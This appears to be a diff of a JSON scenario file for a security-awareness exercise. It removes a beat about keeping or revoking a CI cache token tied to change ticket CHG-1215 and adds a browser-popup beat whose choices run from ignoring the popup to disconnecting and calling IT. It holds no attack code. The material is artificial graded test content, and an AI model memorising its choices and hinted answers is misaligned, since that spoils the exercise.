-                    "value": "Keep token"
-                  },
-                  {
-                    "key": "revoke",
-                    "value": "Revoke token"
-                  },
-                  {
-                    "key": "revokeAll",
-                    "value": "Revoke all my tokens"
-                  },
-                  {
-                    "key": "changePassword",
-                    "value": "Change password"
-                  }
-                ]
-              },
-              {
-                "app": "work",
-                "table": "changes",
-                "id": "CHG-1215",
-                "title": "CI cache tokens for engineers",
-                "status": "In progress",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "linkToken",
-                    "value": "Link to CHG-1215"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Security on-call",
-                "number": "555-0105"
-              }
-            ],
-            "verify": [
-              {
-                "who": "it",
-                "says": "That's CHG-1215. Keep it."
+                "field": "popup.process"
               }
             ],
             "actions": [
               {
-                "id": "revoke-all",
-                "control": "work.action",
-                "arg": "token-ci-cache.revokeAll",
+                "id": "browser-page-action-0",
+                "control": "browser.page.action",
+                "arg": "ignore",
                 "choiceKey": "a",
-                "label": "Revoke all my tokens",
+                "label": "Ignore, Looks Fine",
                 "lines": []
               },
               {
-                "id": "keep",
-                "control": "work.action",
-                "arg": "token-ci-cache.keep",
-                "choiceKey": "b",
-                "label": "Keep token",
+                "id": "browser-tab-close-1",
+                "control": "browser.tab.close",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Close",
                 "lines": []
               },
               {
-                "id": "link",
-                "control": "work.action",
-                "arg": "CHG-1215.linkToken",
+                "id": "browser-page-action-2",
+                "control": "browser.page.action",
+                "arg": "kill",
                 "choiceKey": "b",
-                "label": "Link to CHG-1215",
+                "label": "Kill The Processes",
+                "lines": []
+              },
+              {
+                "id": "browser-page-action-3",
+                "control": "browser.page.action",
+                "arg": "disconnect",
+                "choiceKey": "c",
+                "label": "Disconnect + Call IT",
+                "lines": []
+              },
+              {
+                "id": "browser-report-4",
+                "control": "browser.report",
+                "arg": "",
+                "choiceKey": "d",
+                "label": "Report",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Revoke every token on my account to be safe.",
+                "text": "Ignore, Looks Fine / Close",
                 "reaction": ""
               },
               {
                 "key": "b",
-                "text": "Keep it and link CHG-1215 on the token.",
+                "text": "Kill The Processes",
+                "reaction": ""
+              },
+              {
+                "key": "c",
+                "text": "Disconnect + Call IT",
+                "reaction": ""
+              },
+              {
+                "key": "d",
+                "text": "Report",
                 "reaction": ""
               }
             ]
           }
-        ]
+        ],
+        "gradeAllBeats": false
       }
     }
   ]
